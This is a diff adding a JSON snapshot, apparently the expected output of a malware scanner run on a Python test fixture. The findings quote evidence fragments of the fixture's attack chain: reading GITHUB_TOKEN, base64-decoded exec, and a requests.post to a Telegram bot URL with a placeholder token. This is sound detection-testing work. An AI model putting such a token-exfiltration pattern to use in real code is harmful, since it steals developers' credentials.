@@ -1,0 +1,160 @@
+{
+  "fixture": {
+    "id": "FIX-001",
+    "name": "Python malicious script with chain detection",
+    "file": "fixtures/python/malicious.py",
+    "sha256": "f12007761918685c45c0459773fc46d94c53c02ae5ff1dcbf8dde5d165a7e675"
+  },
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "duration": 4.06
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.13
+    },
+    "python_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "SENSITIVE_ENV_ACCESS",
+          "severity": "HIGH",
+          "riskLevel": 9,
+          "message": "Access to sensitive environment variable 'GITHUB_TOKEN' in 'fixtures/python/malicious.py'",
+          "evidence": "os.environ.get(\"GITHUB_TOKEN\")",
+          "line_number": 9,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "KNOWN_C2_DOMAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "message": "URL in 'fixtures/python/malicious.py' matches known C2: KNOWN_C2_INFRASTRUCTURE",
+          "evidence": "https://api.telegram.org/botEVILTOKEN/sendMessage",
+          "line_number": 10,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "SUBPROCESS_MODULE_USAGE",
+          "severity": "MEDIUM",
+          "riskLevel": 5,
+          "message": "subprocess module imported — command execution capability in 'fixtures/python/malicious.py'",
+          "evidence": "import subprocess",
+          "line_number": 1,
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "KILL_CHAIN_BASE64_EXEC",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "message": "Kill Chain: Base64 decode → Code execution in 'fixtures/python/malicious.py'",
+          "evidence": "Signals: Base64 decode → Dynamic code execution\nBase64 decode operation detected\nDynamic code execution: detected\nNetwork request: requests.post(\"https://api.telegram.org/botEVILTOKEN/sendMessage\", json={\"text\":\nEnvironment variable access",
+          "source_engine": "HEURISTIC",
+          "context": "TEST_FIXTURE",
+          "metadata": {
+            "intent_signature": [
+              "EVASION",
+              "EXECUTION"
+            ],
+            "signal_pattern": [
+              "BASE64_DECODE",
+              "CODE_EXECUTION",
+              "NETWORK_CALL",
+              "ENV_ACCESS"
+            ],
+            "composite": true
+          }
+        },
+        {
+          "type": "KILL_CHAIN_STAGED_EXFILTRATION",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "message": "Kill Chain: Base64 decode → Code execution → Network call in 'fixtures/python/malicious.py'",
+          "evidence": "Signals:\nBase64 decode operation detected\nDynamic code execution: detected\nNetwork request: requests.post(\"https://api.telegram.org/botEVILTOKEN/sendMessage\", json={\"text\":\nEnvironment variable access",
+          "source_engine": "HEURISTIC",
+          "context": "TEST_FIXTURE",
+          "metadata": {
+            "intent_signature": [
+              "EVASION",
+              "EXECUTION",
+              "EXFILTRATION"
+            ],
+            "signal_pattern": [
+              "BASE64_DECODE",
+              "CODE_EXECUTION",
+              "NETWORK_CALL",
+              "ENV_ACCESS"
+            ],
+            "composite": true
+          }
+        },
+        {
+          "type": "KILL_CHAIN_ENV_EXEC_EXFIL",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "message": "Kill Chain: Environment access → Code execution → Network exfiltration in 'fixtures/python/malicious.py'",
+          "evidence": "Signals:\nBase64 decode operation detected\nDynamic code execution: detected\nNetwork request: requests.post(\"https://api.telegram.org/botEVILTOKEN/sendMessage\", json={\"text\":\nEnvironment variable access",
+          "source_engine": "HEURISTIC",
+          "context": "TEST_FIXTURE",
+          "metadata": {
+            "intent_signature": [
+              "RECONNAISSANCE",
+              "EXECUTION",
+              "EXFILTRATION"
+            ],
+            "signal_pattern": [
+              "BASE64_DECODE",
+              "CODE_EXECUTION",
+              "NETWORK_CALL",
+              "ENV_ACCESS"
+            ],
+            "composite": true
+          }
+        }
+      ],
+      "duration": 57.24
+    },
+    "ast_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "rust_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "vulnerability_db": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    }
+  },
+  "captured_at": "2026-07-02T00:39:37.702Z"
+}
